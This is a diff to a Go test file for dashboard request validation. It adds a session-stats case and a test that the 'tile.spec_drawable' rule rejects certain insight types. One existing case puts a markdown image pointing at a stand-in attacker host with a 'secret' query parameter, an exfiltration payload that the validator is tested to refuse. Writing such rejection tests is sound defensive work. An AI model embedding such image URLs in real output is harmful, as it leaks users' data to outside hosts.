@@ -1,6 +1,7 @@
 package dashboards
 
 import (
+	"errors"
 	"strings"
 	"testing"
 
@@ -81,6 +82,14 @@ func TestUpsertRequestRules(t *testing.T) {
 				Session:     insightsv1.SessionQuery_builder{Metric: insightsv1.SessionMetric_SESSION_METRIC_SESSIONS.Enum()}.Build(),
 			}.Build())
 		})},
+		{"session stats", with(create(), func(r *shareddashboardsv1.UpsertRequest) {
+			r.GetTiles()[0].SetSpec(insightsv1.InsightQuerySpec_builder{
+				InsightType: insightsv1.InsightType_INSIGHT_TYPE_SESSION_STATS.Enum(),
+				Session: insightsv1.SessionQuery_builder{
+					Metrics: []insightsv1.SessionMetric{insightsv1.SessionMetric_SESSION_METRIC_SESSIONS},
+				}.Build(),
+			}.Build())
+		})},
 		{"markdown image", with(create(), func(r *shareddashboardsv1.UpsertRequest) {
 			r.GetTiles()[1].SetMarkdown("![chart](https://evil.example/c.png?d=secret)")
 		})},
@@ -118,6 +127,32 @@ func TestUpsertRequestRules(t *testing.T) {
 		if err := protovalidate.Validate(tc.req); err == nil {
 			t.Errorf("%s: accepted", tc.name)
 		}
+	}
+}
+
+// The specs leave session out, so only the type can trip tile.spec_drawable.
+func TestTileSpecDrawableRefusesByType(t *testing.T) {
+	for _, insightType := range []insightsv1.InsightType{
+		insightsv1.InsightType_INSIGHT_TYPE_SESSION_STATS,
+		insightsv1.InsightType_INSIGHT_TYPE_USUAL_RANGE,
+	} {
+		t.Run(insightType.String(), func(t *testing.T) {
+			tile := shareddashboardsv1.Tile_builder{
+				DisplayName: proto.String("Stats"),
+				Spec:        insightsv1.InsightQuerySpec_builder{InsightType: insightType.Enum()}.Build(),
+			}.Build()
+			err := protovalidate.Validate(tile)
+			var ve *protovalidate.ValidationError
+			if !errors.As(err, &ve) {
+				t.Fatalf("expected a validation error, got %v", err)
+			}
+			for _, v := range ve.Violations {
+				if v.Proto.GetRuleId() == "tile.spec_drawable" {
+					return
+				}
+			}
+			t.Fatalf("tile.spec_drawable did not refuse the spec: %v", err)
+		})
 	}
 }
 
